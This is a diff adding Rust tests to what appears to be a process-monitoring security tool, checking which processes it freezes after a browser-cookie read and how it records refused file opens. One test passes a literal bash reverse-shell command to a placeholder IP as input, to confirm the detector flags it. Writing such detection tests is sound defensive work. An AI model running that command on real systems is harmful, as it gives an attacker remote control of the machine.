@@ -232,3 +232,63 @@ fn vigils_own_scan_reads_every_file() {
         assert!(!open_file(&mut w, 41, path, class, false).is_empty(), "{class}");
     }
 }
+
+fn fork_shared(w: &mut World, parent: u32, pid: u32) {
+    w.run(ev(k(parent), USER_CG, EventKind::Fork(ForkEvent { child: k(pid), shares: true })));
+}
+
+fn frozen(f: &[Finding], id: &str) -> Vec<u32> {
+    let f = rule(f, id).unwrap();
+    let mut v: Vec<u32> = f.proposals.iter().filter(|p| p.action == F).flat_map(|p| match &p.target {
+        Target::Processes(v) => v.iter().map(|k| k.pid).collect::<Vec<_>>(),
+        _ => Vec::new(),
+    }).collect();
+    v.sort();
+    v
+}
+
+#[test]
+fn whoever_shares_descriptors_with_the_thief_is_frozen_with_it() {
+    // A reviewer's question (2026-12-23): a child opens the secret, its
+    // parent reads it through the table both use.
+    let mut w = desktop("/usr/bin/python3.12", &["python3", "x.py"]);
+    fork_shared(&mut w, 30, 31);
+    snap(&mut w, 32, 30, "/usr/bin/sleep", &["sleep", "9"], USER_CG);
+    assert_eq!(frozen(&open_file(&mut w, 31, COOKIES, "browser_secrets", false), "browser_secrets_read"), [30, 31, 32]);
+    // A plain child has a table of its own; its parent may be the session.
+    let mut w = desktop("/usr/bin/python3.12", &["python3", "x.py"]);
+    w.run(ev(k(30), USER_CG, EventKind::Fork(ForkEvent { child: k(31), shares: false })));
+    assert_eq!(frozen(&open_file(&mut w, 31, COOKIES, "browser_secrets", false), "browser_secrets_read"), [31]);
+}
+
+#[test]
+fn a_program_about_to_be_started_takes_nobody_with_it() {
+    // posix_spawn: until its exec the child runs in its parent's memory. The
+    // finding about that exec is about the new program, not about the parent.
+    let mut w = World::new(Profile::Server);
+    nginx(&mut w);
+    fork_shared(&mut w, 10, 11);
+    let cg = w.service_cg;
+    let f = exec(&mut w, 11, 10, "/usr/bin/bash", &["bash", "-c", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"], cg);
+    assert_eq!(frozen(&f, "reverse_shell_args"), [11]);
+}
+
+#[test]
+fn a_refused_open_says_so() {
+    let mut w = desktop("/usr/bin/python3.12", &["python3", "x.py"]);
+    let mut e = ev(k(30), USER_CG, EventKind::FileAccess(FileAccessEvent {
+        file: FileKey { dev: 1, ino: 5555, generation: 0, ctime_sec: 0, ctime_nsec: 0, subvol: 0 },
+        path: COOKIES.into(),
+        class: "browser_secrets".into(),
+        write: false,
+        op: Default::default(),
+        denied: true,
+    }));
+    let f = w.run(e.clone());
+    let r = rule(&f, "browser_secrets_read").unwrap();
+    assert!(r.evidence.contains(&("open".to_string(), "refused by the kernel, nothing was read".to_string())), "{:?}", r.evidence);
+    let EventKind::FileAccess(x) = &mut e.kind else { unreachable!() };
+    x.denied = false;
+    let f = w.run(e);
+    assert!(!rule(&f, "browser_secrets_read").unwrap().evidence.iter().any(|(k, _)| k == "open"));
+}
